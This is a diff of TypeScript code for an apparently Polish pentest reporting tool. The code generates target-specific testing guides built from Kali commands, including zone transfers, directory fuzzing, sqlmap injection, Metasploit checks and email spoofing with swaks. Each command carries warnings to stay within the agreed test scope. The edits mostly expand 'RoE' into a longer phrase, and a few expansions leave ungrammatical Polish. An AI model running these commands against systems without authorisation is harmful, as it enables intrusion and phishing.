   return "Ogólna weryfikacja — potwierdź wersję (banner + plik/nagłówek), porównaj przedział podatnych wersji z PoC, wykonaj nieinwazyjny check (MSF check / szablon Nuclei), a potem pojedyncze żądanie 1:1 w Burp Repeaterze z zapisem odpowiedzi.";
 }
 /** Rozszerzony, czytelny opis CVE dla karty Priorytety (metryki + tytuł + opis + podatne zakresy). */
@@ -9029,7 +9060,7 @@ function priorityPentestGuide(f: Facts, label: string, detail: string): string {
   if (/takeover|dangling|porzucone cname/.test(t)) {
     g = {
       meaning: "Rekord DNS wskazuje na zwolniony zasób usługi hostingowej — jeśli ktoś zarejestruje tę nazwę, przejmie ruch i treść pod zaufaną subdomeną (phishing, kradzież cookies domeny nadrzędnej, obejście allowlisty).",
-      steps: "1) Potwierdź łańcuch CNAME i odpowiedź hosta (dig +short CNAME, curl -skL). 2) Sprawdź u dostawcy usługi, czy zasób jest wolny i jak wygląda weryfikacja własności. 3) Nie publikuj treści — zrób kontrolowany dowód (np. unikalny plik/token) tylko w RoE i po uzgodnieniu z właścicielem. 4) Opisz właścicielowi: usuń rekord CNAME/NS albo odzyskaj zasób.",
+      steps: "1) Potwierdź łańcuch CNAME i odpowiedź hosta (dig +short CNAME, curl -skL). 2) Sprawdź u dostawcy usługi, czy zasób jest wolny i jak wygląda weryfikacja własności. 3) Nie publikuj treści — zrób kontrolowany dowód (np. unikalny plik/token) tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE) i po uzgodnieniu z właścicielem. 4) Opisz właścicielowi: usuń rekord CNAME/NS albo odzyskaj zasób.",
       tools: `dig +short CNAME ${host} · dig +short A ${host} · curl -skIL ${origin}/ · whois/nslookup dla CNAME`,
       burp: "Target → Scope dodaj host; Repeater z Host: [subdomena]; porównaj odpowiedź z produkcją (strona parkingu/błąd usługi = trop); zapisz nagłówki i ciało odpowiedzi.",
       proof: "zapisany CNAME + odpowiedź HTTP hosta z datą (zredagowana) + potwierdzenie u dostawcy, że zasób jest nieprzypisany.",
@@ -9037,7 +9068,7 @@ function priorityPentestGuide(f: Facts, label: string, detail: string): string {
   } else if (/axfr|transfer strefy/.test(t)) {
     g = {
       meaning: "Serwer DNS oddaje pełną strefę każdemu pytającemu — atakujący dostaje mapę hostów wewnętrznych, dev, SRV, TXT i potencjalne cele bez skanowania.",
-      steps: `1) Zanotuj NS z karty DNS. 2) Powtórz dig AXFR @[NS] ${base} na każdym autorytatywnym NS. 3) Porównaj rekordy z CT/subdomenami i oznacz nowe hosty do testu (w RoE). 4) Zgłoś otwarty transfer jako wysokie ryzyko.`,
+      steps: `1) Zanotuj NS z karty DNS. 2) Powtórz dig AXFR @[NS] ${base} na każdym autorytatywnym NS. 3) Porównaj rekordy z CT/subdomenami i oznacz nowe hosty do testu (w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)). 4) Zgłoś otwarty transfer jako wysokie ryzyko.`,
       tools: `dig @[NS] ${base} AXFR · dnsx -d ${base} -a -resp -silent · nmap -Pn -p 53 --script dns-zone-transfer --script-args dns-zone-transfer.domain=${base} ${host}`,
       burp: "Burp nie testuje AXFR — użyj go do weryfikacji hostów ujawnionych w strefie (Scope + Repeater na nowe nazwy).",
       proof: "zapisany wynik dig AXFR z listą rekordów (dowód otwartego transferu) lub zrzut odmowy po naprawie.",
@@ -9120,10 +9151,10 @@ function priorityPentestGuide(f: Facts, label: string, detail: string): string {
   } else if (/spoofing|spf|dmarc|dkim|caa|certyfikat|poczta|e-mail|dnssec/.test(t)) {
     g = {
       meaning: "Błędy konfiguracji poczty i DNS pozwalają podszyć się pod domenę (phishing), wystawić nieautoryzowany certyfikat albo utrudniają weryfikację własności domeny.",
-      steps: `1) Potwierdź rekordy: dig TXT ${base}, dig TXT _dmarc.${base}, dig CAA ${base}, dig DS ${base}. 2) Sprawdź politykę SPF (limit 10 lookupów, -all) i DMARC (p/quarantine/reject, sp, t=y). 3) CAA/DNSSEC porównaj z delegacją u rejestratora. 4) Test wysyłki podszytej wiadomości tylko w RoE do własnej skrzynki.`,
+      steps: `1) Potwierdź rekordy: dig TXT ${base}, dig TXT _dmarc.${base}, dig CAA ${base}, dig DS ${base}. 2) Sprawdź politykę SPF (limit 10 lookupów, -all) i DMARC (p/quarantine/reject, sp, t=y). 3) CAA/DNSSEC porównaj z delegacją u rejestratora. 4) Test wysyłki podszytej wiadomości tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE) do własnej skrzynki.`,
       tools: `dig +short TXT ${base} · dig +short TXT _dmarc.${base} · dig +short CAA ${base} · dig +dnssec ${base} SOA · swaks --to [test] --from spoof@${base} --server [mx]`,
       burp: "Burp nie testuje poczty — użyj Collaboratora/interactsh do weryfikacji callbacków, a rekordy DNS udokumentuj jako dowód konfiguracji.",
-      proof: "zapisane rekordy DNS/TXT + analiza polityki; test dostarczenia tylko w uzgodnionym RoE z wynikiem (spam/quarantine/reject).",
+      proof: "zapisane rekordy DNS/TXT + analiza polityki; test dostarczenia tylko w uzgodnionym uzgodniony zakres testu (Rules of Engagement, czyli RoE) z wynikiem (spam/quarantine/reject).",
     };
   } else if (/cve dopasowane do aplikacji|cpe\/wersj|wersje aplikacji|exploit matrix|playbook exploit/.test(t)) {
     g = {
@@ -9144,15 +9175,15 @@ function priorityPentestGuide(f: Facts, label: string, detail: string): string {
   } else if (/subdomen|rekon|wayback|historyczn|inwentarz/.test(t)) {
     g = {
       meaning: "Szerszy inwentarz hostów i historycznych URL-i ujawnia zapomniane panele, staging, backupy i stare endpointy, które często nie mają aktualnych zabezpieczeń.",
-      steps: "1) Uzupełnij subdomeny (subfinder/amass/CT) i sprawdź żywotność (httpx). 2) Historyczne URL-e pobierz z waybackurls/gau i przefiltruj pod parametry/pliki. 3) Nowe hosty dodaj do Scope Burpa (tylko w RoE). 4) Dla każdego żywego hosta zrób szybki fingerprint i porównaj z produkcją.",
+      steps: "1) Uzupełnij subdomeny (subfinder/amass/CT) i sprawdź żywotność (httpx). 2) Historyczne URL-e pobierz z waybackurls/gau i przefiltruj pod parametry/pliki. 3) Nowe hosty dodaj do Scope Burpa (tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)). 4) Dla każdego żywego hosta zrób szybki fingerprint i porównaj z produkcją.",
       tools: `subfinder -d ${base} -silent | httpx -silent -status-code -title -tech-detect · waybackurls ${base} | head -200 · gau ${base} --threads 2`,
       burp: "Target → Scope → Add dla nowych hostów; Site map + HTTP history; Repeater dla starych endpointów (status 200/401/403).",
-      proof: "lista nowych hostów/URL-i z kodem odpowiedzi i potwierdzeniem, że należą do celu (w RoE).",
+      proof: "lista nowych hostów/URL-i z kodem odpowiedzi i potwierdzeniem, że należą do celu (w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)).",
     };
   } else {
     g = {
       meaning: "Sygnał z danych pasywnych wskazuje obszar do ręcznej weryfikacji — sam w sobie nie jest dowodem podatności, ale zawęża zakres testu.",
-      steps: "1) Potwierdź obserwację komendą z opisu/Attack surface. 2) Sprawdź, czy zasób należy do celu i jest osiągalny. 3) Przeprowadź test nieinwazyjny (banner, Repeater 1:1, check), zapisz wynik. 4) Dopiero przy potwierdzeniu wykonaj głębszy test w labie/stagingu w RoE.",
+      steps: "1) Potwierdź obserwację komendą z opisu/Attack surface. 2) Sprawdź, czy zasób należy do celu i jest osiągalny. 3) Przeprowadź test nieinwazyjny (banner, Repeater 1:1, check), zapisz wynik. 4) Dopiero przy potwierdzeniu wykonaj głębszy test w labie/stagingu w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).",
       tools: `nmap -sV -Pn -p ${(f.openPorts || []).slice(0, 10).join(",") || "80,443"} ${host} · curl -skI ${origin}/ · whatweb ${origin}/`,
       burp: "HTTP history → znajdź powiązane żądanie → Repeater; porównaj odpowiedź bazową i po modyfikacji; zapisz dowód.",
       proof: "żądanie + odpowiedź (status, nagłówki, czas) lub banner/plik potwierdzający obserwację, z datą i komendą.",
@@ -9175,11 +9206,11 @@ function kaliQuickTools(f: Facts): string {
     "nuclei (szablony CVE/exposure, -rl 10) — nieinwazyjny check",
     "testssl.sh / sslscan / openssl — TLS i certyfikaty",
     "waybackurls / gau — historyczne URL-e i parametry",
-    "ffuf / dirsearch / feroxbuster + katana — treść i endpointy (mały rate, w RoE)",
+    "ffuf / dirsearch / feroxbuster + katana — treść i endpointy (mały rate, w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE))",
     "interactsh-client — blind SSRF/XXE/RCE (odpowiednik Collaboratora)",
   ];
   const cond: string[] = [];
-  if (f.pageInfo?.endpoints?.length || f.pageInfo?.params?.length || f.pageInfo?.forms) cond.push("sqlmap / dalfox / commix / arjun (parametry i endpointy — tylko w RoE, ostrożne ustawienia)");
+  if (f.pageInfo?.endpoints?.length || f.pageInfo?.params?.length || f.pageInfo?.forms) cond.push("sqlmap / dalfox / commix / arjun (parametry i endpointy — tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE), ostrożne ustawienia)");
   if (has(/wordpress|woocommerce/) || f.wpChecks?.length) cond.push("WPScan (wtyczki/motywy/użytkownicy)");
   if (has(/drupal|joomla|magento/)) cond.push("droopescan (CMS)");
   if (has(/graphql/) || (f.pageInfo?.endpoints || []).some(e => /graphql/i.test(e))) cond.push("InQL / graphql-cop (schemat i autoryzacja GraphQL)");
@@ -9189,13 +9220,13 @@ function kaliQuickTools(f: Facts): string {
   if (hasPort(22)) cond.push("ssh-audit (algorytmy SSH)");
   if (hasPort(445, 139)) cond.push("smbclient / enum4linux-ng / netexec (SMB anonimowo)");
   if (hasPort(389, 636, 3268, 3269)) cond.push("ldapsearch (LDAP rootDSE)");
-  if (hasPort(5985, 5986)) cond.push("evil-winrm (tylko konta testowe w RoE)");
+  if (hasPort(5985, 5986)) cond.push("evil-winrm (tylko konta testowe w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE))");
   if (hasPort(21, 22, 23, 25, 110, 143, 3389, 5900) || f.openAdminPanels?.length) cond.push("hydra (WYŁĄCZNIE z pisemną zgodą i kontami testowymi — bez brute-force na produkcji)");
   if (hasPort(3306, 5432, 6379, 27017, 9200, 1433, 1521, 5984, 9042, 8086, 7474)) cond.push("klienty baz (mysql/psql/redis-cli/mongosh/curl) — tylko odczyt wersji/statusu, bez pobierania danych");
   if (hasPort(2375, 2376, 6443, 10250)) cond.push("kubectl / kube-hunter / curl Docker API (anonimowy dostęp read-only)");
-  return `${out.join(" · ")}${cond.length ? `\n+ dopasowane do sygnałów: ${cond.join(" · ")}` : ""}\nPełne karty narzędzi z komendami „Kopiuj”, opisem wyniku, dowodem i zasadami RoE: karta „🗺️ Attack surface — dla pentestera” → sekcja „🧰 Arsenał Kali Linux”.`;
+  return `${out.join(" · ")}${cond.length ? `\n+ dopasowane do sygnałów: ${cond.join(" · ")}` : ""}\nPełne karty narzędzi z komendami „Kopiuj”, opisem wyniku, dowodem i zasadami uzgodnionego zakresu testu (Rules of Engagement, czyli RoE): karta „🗺️ Attack surface — dla pentestera” → sekcja „🧰 Arsenał Kali Linux”.`;
 }
-/** Arsenał Kali Linux dla konkretnego celu: zawsze pełny (baseline + narzędzia warunkowe), z komendami do skopiowania, opisem wyniku, dowodem i RoE. */
+/** Arsenał Kali Linux dla konkretnego celu: zawsze pełny (baseline + narzędzia warunkowe), z komendami do skopiowania, opisem wyniku, dowodem i uzgodniony zakres testu (Rules of Engagement, czyli RoE). */
 function kaliArsenalHtml(f: Facts): string {
   const host = f.hostname || (f.ip && f.ip.includes(":") ? `[${f.ip}]` : f.ip || "[cel]");
   const base = f.baseDomain || f.hostname || "[domena]";
@@ -9223,7 +9254,7 @@ function kaliArsenalHtml(f: Facts): string {
       `⌨️ ${copy}<br>` +
       `📖 <b>jak czytać wynik:</b> ${esc(read)}<br>` +
       `📄 <b>dowód:</b> ${esc(proof)}` +
-      (roe ? `<br>⚠️ <b>RoE / tempo:</b> ${esc(roe)}` : ""),
+      (roe ? `<br>⚠️ <b>Rules of Engagement (czyli RoE) / tempo:</b> ${esc(roe)}` : ""),
     );
   };
 
@@ -9244,7 +9275,7 @@ function kaliArsenalHtml(f: Facts): string {
     `whatweb -a 3 --color=never ${origin}/ | tee whatweb-${host}.txt`,
     "Wypisuje pary [Technologia, wersja] oraz nagłówki i cookie. Agresja 3 wysyła dodatkowe sondy (pliki typowe dla CMS) — jeśli wynik jest sprzeczny z nagłówkiem, potwierdź ręcznie w curl/Repeaterze.",
     "output whatweb (z wersjami) + porównanie z nagłówkami z Burpa.",
-    "Poziom agresji 3 wysyła dodatkowe żądania — używaj tylko w RoE; na produkcji preferuj -a 1.",
+    "Poziom agresji 3 wysyła dodatkowe żądania — używaj tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); na produkcji preferuj -a 1.",
   );
   tool(
     "curl",
@@ -9253,7 +9284,7 @@ function kaliArsenalHtml(f: Facts): string {
     `curl -skI ${origin}/\ncurl -skL -D - -o /dev/null ${origin}/\ncurl -sk -X OPTIONS -i ${origin}/`,
     "Pierwsze żądanie: status i nagłówki (HSTS, CSP, X-Frame-Options, Set-Cookie, Location). Drugie: pełny łańcuch przekierowań i finalny URL. Trzecie: nagłówek Allow z metodami HTTP — porównaj z kartą metod.",
     "zapisane nagłówki (curl -D headers.txt) i statusy; porównanie z kartą nagłówków HTTP / bezpieczeństwa.",
-    "OPTIONS/TRACE i modyfikujące metody (PUT/DELETE) tylko w RoE; nie fuzzuj bez limitu.",
+    "OPTIONS/TRACE i modyfikujące metody (PUT/DELETE) tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); nie fuzzuj bez limitu.",
   );
   tool(
     "Burp Suite (Community/Pro)",
@@ -9262,14 +9293,14 @@ function kaliArsenalHtml(f: Facts): string {
     `export HTTP_PROXY=http://127.0.0.1:8080 HTTPS_PROXY=http://127.0.0.1:8080\ncurl -sk -x http://127.0.0.1:8080 ${origin}/\n# Burp: Target → Scope → Add ${origin}; Proxy → HTTP history; Repeater (Ctrl+R); BApps → Autorize / Param Miner / InQL`,
     "HTTP history: filtruj po statusie/rozmiarze/MIME, szukaj parametrów i tokenów. Repeater: porównuj odpowiedź bazową i po payloadzie (status, długość, czas). Collaborator: callback DNS/HTTP potwierdza blind SSRF/XXE/RCE. Autorize: kolor czerwony = brak autoryzacji przy sesji B. Logger++: pełny zapis żądań do dowodu.",
     "Save items / eksport żądań i odpowiedzi z Repeatera; zrzut callbacku Collaboratora; wynik Autorize z porównaniem sesji A/B.",
-    "Scope tylko na cel (i hosty z RoE). Intruder z małą listą, bez brute-force; Scanner Pro tylko w oknie RoE; nie wysyłaj destrukcyjnych payloadów na produkcję.",
+    "Scope tylko na cel (i hosty z uzgodniony zakres testu (Rules of Engagement, czyli RoE)). Intruder z małą listą, bez brute-force; Scanner Pro tylko w oknie uzgodnionego zakresu testu (Rules of Engagement, czyli RoE); nie wysyłaj destrukcyjnych payloadów na produkcję.",
   );
   tool(
     "subfinder + httpx",
     "subfinder zbiera subdomeny z pasywnych źródeł (CT, DNS, API), httpx sprawdza żywotność, status, tytuł, technologie i TLS.",
     `uzupełnia dane CT/OSINT dla ${base} (w sesji: ${f.subdomainCount ?? f.discoveredSubdomains?.length ?? 0} subdomen / ${f.discoveredSubdomains?.length ?? 0} nazw) i znajduje staging, panele oraz hosty spoza głównego zakresu.`,
     `subfinder -d ${base} -silent | tee subs-${base}.txt\nhttpx -l subs-${base}.txt -silent -status-code -title -tech-detect -o live-${base}.txt`,
-    "Żywe hosty z kodem HTTP, tytułem i technologią; 200/401/403 w scope to nowe cele do mapowania; porównaj z listą CT/subdomen z kart. Hosty poza zakresem RoE pomiń.",
+    "Żywe hosty z kodem HTTP, tytułem i technologią; 200/401/403 w scope to nowe cele do mapowania; porównaj z listą CT/subdomen z kart. Hosty poza uzgodnionym zakresem testu (Rules of Engagement, czyli RoE) pomiń.",
     "pliki subs-*.txt i live-*.txt + żądanie z Burpa dla każdego nowego żywego hosta.",
     "Zapytania DNS/HTTP są aktywne — uruchamiaj tylko dla domen w uzgodnionym zakresie i z rozsądnym tempem.",
   );
@@ -9278,9 +9309,9 @@ function kaliArsenalHtml(f: Facts): string {
     "enumeracja subdomen i mapowanie relacji (ASN, whois, passive DNS) w trybie passive/active.",
     `głębszy rekonesans dla ${base} niż samo CT; ujawnia zapomniane hosty dev/staging oraz relacje sieciowe (AS${f.asn ? asnNumber(f.asn) : "?"}).`,
     `amass enum -passive -d ${base} -o amass-${base}.txt`,
-    "Nowe nazwy hostów, których nie ma w CT/subfinderze — potencjalne środowiska nieprodukcyjne. Tryb passive korzysta z publicznych źródeł; active wysyła zapytania DNS (w RoE).",
+    "Nowe nazwy hostów, których nie ma w CT/subfinderze — potencjalne środowiska nieprodukcyjne. Tryb passive korzysta z publicznych źródeł; active wysyła zapytania DNS (w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)).",
     "amass-*.txt + weryfikacja żywotności httpx/dig dla nowych hostów.",
-    "Domyślnie używaj -passive; tryby active/intel tylko w RoE (mogą być głośne).",
+    "Domyślnie używaj -passive; tryby active/intel tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE) (mogą być głośne).",
   );
   tool(
     "dig / dnsx",
@@ -9289,16 +9320,16 @@ function kaliArsenalHtml(f: Facts): string {
     `dig +short A ${host} && dig +short AAAA ${host}\ndig +short CNAME ${host} && dig +short MX ${base}\ndig +short TXT ${base} && dig +short TXT _dmarc.${base}\ndig +short CAA ${base}\ndig @[NS] ${base} AXFR\ndnsx -d ${base} -a -resp -silent`,
     "Porównaj rekordy z kartą DNS (mogły się zmienić). AXFR powinien zwrócić 'Transfer failed'/refused — jeśli zwraca rekordy strefy, to otwarty transfer. CNAME wskazujący nieistniejący zasób = trop takeover. CAA bez issue/issuewild = każdy CA może wystawić cert.",
     "zapisane wyniki dig/dnsx (przekieruj do pliku) + zrzut odpowiedzi AXFR (rekordy albo odmowa).",
-    "AXFR i dnsx to aktywne zapytania — tylko w RoE; zapytania DNS są lekkie, ale nie wykonuj AXFR na serwerach spoza zakresu.",
+    "AXFR i dnsx to aktywne zapytania — tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); zapytania DNS są lekkie, ale nie wykonuj AXFR na serwerach spoza zakresu.",
   );
   tool(
     "theHarvester",
     "OSINT: zbiera e-maile, subdomeny, hosty i nazwy organizacji z publicznych źródeł (wyszukiwarki, crt.sh, itp.).",
-    `buduje listę kontaktów i dodatkowych hostów dla ${base}${f.htmlEmails?.length ? ` (w HTML znaleziono już ${f.htmlEmails.length} adresów)` : ""}, przydatną do oceny polityki kont i phishingu w RoE.`,
+    `buduje listę kontaktów i dodatkowych hostów dla ${base}${f.htmlEmails?.length ? ` (w HTML znaleziono już ${f.htmlEmails.length} adresów)` : ""}, przydatną do oceny polityki kont i phishingu w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).`,
     `theHarvester -d ${base} -b duckduckgo,bing,crtsh -l 200 -f harvester-${base}`,
     "E-maile i subdomeny z poszczególnych źródeł; nowe nazwy hostów dodaj do weryfikacji httpx/dig; adresy e-mail pozwalają ocenić format konta i politykę — nie wysyłaj do nich maili bez zgody.",
     "plik harvester-*.html/json + lista nowych hostów do Scope.",
-    "Źródła publiczne (pasywne), ale respektuj limity wyszukiwarek; testy poczty tylko w RoE.",
+    "Źródła publiczne (pasywne), ale respektuj limity wyszukiwarek; testy poczty tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).",
   );
   tool(
     "katana",
@@ -9307,7 +9338,7 @@ function kaliArsenalHtml(f: Facts): string {
     `katana -u ${origin}/ -js-crawl -depth 2 -concurrency 5 -rate-limit 10 -o katana-${host}.txt`,
     "Lista URL-i, w tym z parametrami i endpointami API; pliki JS do dalszej analizy (gitleaks/retire). Nowe ścieżki dodaj do Site map Burpa i sprawdź autoryzację (Autorize).",
     "katana-*.txt + żądania i odpowiedzi z Burpa dla nowych endpointów.",
-    "Aktywne żądania — ograniczaj głębokość i rate; tylko w RoE.",
+    "Aktywne żądania — ograniczaj głębokość i rate; tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).",
   );
   tool(
     "ffuf / dirsearch / feroxbuster",
@@ -9316,7 +9347,7 @@ function kaliArsenalHtml(f: Facts): string {
     `ffuf -u ${origin}/FUZZ -w /usr/share/seclists/Discovery/Web-Content/common.txt -mc 200,204,301,302,403 -t 20 -rate 20 -o ffuf-${host}.json\ndirsearch -u ${origin}/ -e conf,config,bak,sql,zip,env,git,old,log -x 404 --max-rate 10\nferoxbuster -u ${origin}/ -w /usr/share/seclists/Discovery/Web-Content/raft-small-words.txt -t 10 --rate-limit 20 -o ferox-${host}.txt`,
     "Nietypowe 200/403 (backupy, .git, .env, panele, API), 301 do katalogu, rozmiar odpowiedzi inny niż w odpowiedzi bazowej. 403 też może oznaczać istniejący zasób — potwierdź w Repeaterze; porównaj z sekcją ekspozycji.",
     "ffuf-*.json + potwierdzenie GET w Repeaterze (status, nagłówki, zredagowany fragment).",
-    "Używaj małego rate (-rate/--max-rate) i tylko w RoE; bez fuzzowania bez limitu. Nie pobieraj baz/danych po znalezieniu.",
+    "Używaj małego rate (-rate/--max-rate) i tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); bez fuzzowania bez limitu. Nie pobieraj baz/danych po znalezieniu.",
   );
   tool(
     "nikto",
@@ -9325,7 +9356,7 @@ function kaliArsenalHtml(f: Facts): string {
     `nikto -h ${origin}/ -Tuning 1 -maxtime 300${isHttps ? " -ssl" : ""} -o nikto-${host}.txt -Format txt`,
     "Linie '+ /ścieszka' to znalezione pliki/nagłówki, a 'OSVDB/CVE' to znane problemy — nikto ma false positives, każdą pozycję potwierdź w Repeaterze/curl. -Tuning 1 ogranicza do ciekawych plików/konfiguracji.",
     "nikto-*.txt + potwierdzenie trafień w Burp Repeaterze.",
-    "Skan wolny i głośny — niski priorytet, poza godzinami szczytu, tylko w RoE.",
+    "Skan wolny i głośny — niski priorytet, poza godzinami szczytu, tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).",
   );
   tool(
     "nuclei",
@@ -9338,7 +9369,7 @@ function kaliArsenalHtml(f: Facts): string {
       : `nuclei -u ${origin}/ -tags exposure,misconfig,panel -severity critical,high,medium -rl 20 -o nuclei-${host}.txt`,
     "[id] [matched] URL oznacza trafienie szablonu — potwierdź ręcznie w Repeaterze lub przez check. 'no templates provided' oznacza brak szablonu w lokalnej wersji (uruchom nuclei -update-templates); sprawdź: find ~/.local/nuclei-templates -iname '*[CVE-ID]*'.",
     "nuclei-*.txt + żądanie/odpowiedź z Repeatera potwierdzające trafienie.",
-    "Ustaw -rl (rate limit), unikaj szablonów destrukcyjnych/DoS; tylko w RoE.",
+    "Ustaw -rl (rate limit), unikaj szablonów destrukcyjnych/DoS; tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).",
   );
   tool(
     "testssl.sh / sslscan",
@@ -9347,7 +9378,7 @@ function kaliArsenalHtml(f: Facts): string {
     `testssl.sh --full --color 0 ${host}:443 > testssl-${host}.txt\nsslscan --show-certificate ${host}:443`,
     "Szukaj 'SSLv2/SSLv3/TLS 1.0 offered', 'VULNERABLE', 'certificate expired', słabych szyfrów (RC4/3DES/CBC) i niezgodności SAN z hostem. Porównaj certyfikat z CT (daty, SAN, wystawca).",
     "testssl-*.txt / output sslscan + SAN i daty certyfikatu (openssl x509).",
-    "Połączenia TLS są lekkie, ale pełny testssl wysyła wiele prób — tylko w RoE, najlepiej poza godzinami szczytu.",
+    "Połączenia TLS są lekkie, ale pełny testssl wysyła wiele prób — tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE), najlepiej poza godzinami szczytu.",
   );
   tool(
     "openssl",
@@ -9369,7 +9400,7 @@ function kaliArsenalHtml(f: Facts): string {
         : `searchsploit -u   # aktualizacja bazy\nsearchsploit [produkt] [wersja]\nsearchsploit -m [EDB-ID]`,
     "Kolumny Title | Path (plik .txt/.rb/.py). 'Exploit Title' dopasowany do wersji = trop; otwórz plik i sprawdź warunki (uwierzytelnienie, endpoint, parametr). -w dodaje linki do www; -m kopiuje exploit lokalnie.",
     "wynik searchsploit + kopia exploita (jeśli jest) z numerem EDB-ID; bez uruchamiania na produkcji.",
-    "Uruchamiaj PoC tylko w labie/kopii; na produkcji najpierw check/1:1 w Repeaterze, w RoE.",
+    "Uruchamiaj PoC tylko w labie/kopii; na produkcji najpierw check/1:1 w Repeaterze, w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).",
   );
   tool(
     "msfconsole (Metasploit)",
@@ -9378,11 +9409,11 @@ function kaliArsenalHtml(f: Facts): string {
       ? `dopasowuje moduł do CVE z sesji (${cveIds.slice(0, 3).join(", ")}); 'check' pozwala potwierdzić podatność bez pełnej eksploatacji.`
       : `wyszukiwanie modułów dla wykrytego stacku (${versioned.slice(0, 3).join(", ") || "brak wersji"}) i usług z otwartych portów.`,
     cveIds.length
-      ? `msfconsole -q\nsearch cve:${cveNumber(cveIds[0])}\nuse [moduł-z-sekcji-Podatności]\nset RHOSTS ${host}\nshow options\ncheck\n# run dopiero po check = vulnerable, na kopii/labie i w RoE`
+      ? `msfconsole -q\nsearch cve:${cveNumber(cveIds[0])}\nuse [moduł-z-sekcji-Podatności]\nset RHOSTS ${host}\nshow options\ncheck\n# run dopiero po check = vulnerable, na kopii/labie i w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)`
       : `msfconsole -q\nsearch ${(versioned[0] || f.serverHeader || "apache").toLowerCase().split(/[^a-z0-9]+/)[0] || "apache"}\nuse [moduł]\nset RHOSTS ${host}\nshow options\ncheck`,
     "'check' zwraca 'The target is vulnerable/not exploitable' (nie wszystkie moduły obsługują check); auxiliary uruchamiasz przez 'run'. Brak modułu lokalnie = git pull w frameworku i reload_all. Pełny exploit zmienia stan — tylko lab/kopia.",
     "output check + żądania z Burpa (jeśli ruch przez proxy) i banner potwierdzający wersję.",
-    "check/run tylko w RoE; pełny exploit najpierw na labie/stagingu; przy eksploatacji przez proxy ustaw PROXIES w module.",
+    "check/run tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); pełny exploit najpierw na labie/stagingu; przy eksploatacji przez proxy ustaw PROXIES w module.",
   );
   tool(
     "waybackurls / gau",
@@ -9391,7 +9422,7 @@ function kaliArsenalHtml(f: Facts): string {
     `waybackurls ${base} | tee wayback-${base}.txt\ngau ${base} --threads 2 | tee gau-${base}.txt\ncat wayback-${base}.txt gau-${base}.txt | sort -u | httpx -silent -status-code -mc 200,401,403`,
     "Stare ścieżki i parametry; sprawdź żywotność przez httpx/curl. Parametry z historycznych URL-i testuj w Burpie (XSS/SQLi/SSRF według PoC) — często dotyczą starych, nieaktualnych endpointów.",
     "lista żywych historycznych URL-i + odpowiedź z Repeatera dla znalezionych ścieżek.",
-    "Pobieranie historii jest pasywne; aktywne httpx/curl na żywych ścieżkach tylko w RoE.",
+    "Pobieranie historii jest pasywne; aktywne httpx/curl na żywych ścieżkach tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).",
   );
   tool(
     "interactsh-client",
@@ -9400,7 +9431,7 @@ function kaliArsenalHtml(f: Facts): string {
     `interactsh-client -v -o interactsh-${host}.log\n# wklej wygenerowany adres [unikalny].oast.pro w pole URL / XML / nagłówek w Burp Repeaterze`,
     "Callback DNS/HTTP z unikalnym identyfikatorem = serwer wykonał żądanie. Zapisz czas, źródło (parametr/endpoint) i pełny adres. Brak callbacku nie zawsze wyklucza SSRF (np. egress filtrowany).",
     "log interactsh-*.log z callbackiem + żądanie z Repeatera zawierające adres OOB.",
-    "Używaj wyłącznie do potwierdzenia własnych testów w RoE; nie kieruj serwera na cudze usługi.",
+    "Używaj wyłącznie do potwierdzenia własnych testów w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); nie kieruj serwera na cudze usługi.",
   );
   tool(
     "wafw00f",
@@ -9408,8 +9439,8 @@ function kaliArsenalHtml(f: Facts): string {
     `sesja wskazuje WAF: ${f.waf || "brak w danych pasywnych"}${f.edgeProvider ? ` · CDN/edge: ${f.edgeProvider}` : ""}; wafw00f potwierdza i pomaga dobrać tempo testów oraz szukać bezpośredniego originu.`,
     `wafw00f -a ${origin}/ -o wafw00f-${host}.txt`,
     "'is behind [nazwa] WAF' = potwierdzony WAF; 'No WAF detected' = brak sygnału (może być ukryty). WAF nie oznacza braku podatności — testuj też origin (jeśli w zakresie) i porównuj odpowiedzi.",
-    "output wafw00f + porównanie nagłówków/odpowiedzi z CDN i bezpośredniego IP (w RoE).",
-    "Lekkie sondy, ale mogą być logowane — tylko w RoE; nie próbuj obejścia WAF poza zakresem.",
+    "output wafw00f + porównanie nagłówków/odpowiedzi z CDN i bezpośredniego IP (w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)).",
+    "Lekkie sondy, ale mogą być logowane — tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); nie próbuj obejścia WAF poza zakresem.",
   );
   tool(
     "tcpdump",
@@ -9430,7 +9461,7 @@ function kaliArsenalHtml(f: Facts): string {
       `sqlmap -u "${origin}/?[parametr]=test" --batch --level=1 --risk=1 --random-agent\nsqlmap -r request.txt --batch --level=1 --risk=1 --dbms=[typ]   # request.txt = żądanie skopiowane z Burp Repeatera`,
       "Komunikaty 'parameter is vulnerable' + typ wstrzyknięcia i DBMS. 'all tested parameters do not appear injectable' przy level/risk=1 nie wyklucza SQLi (spróbuj większego level tylko w labie). Nie używaj --dump na produkcji — dowodem ma być wersja/DBMS, nie dane.",
       "output sqlmap + żądanie/odpowiedź z Repeatera pokazujące różnicę (błąd SQL/boolean/time) + potwierdzenie DBMS.",
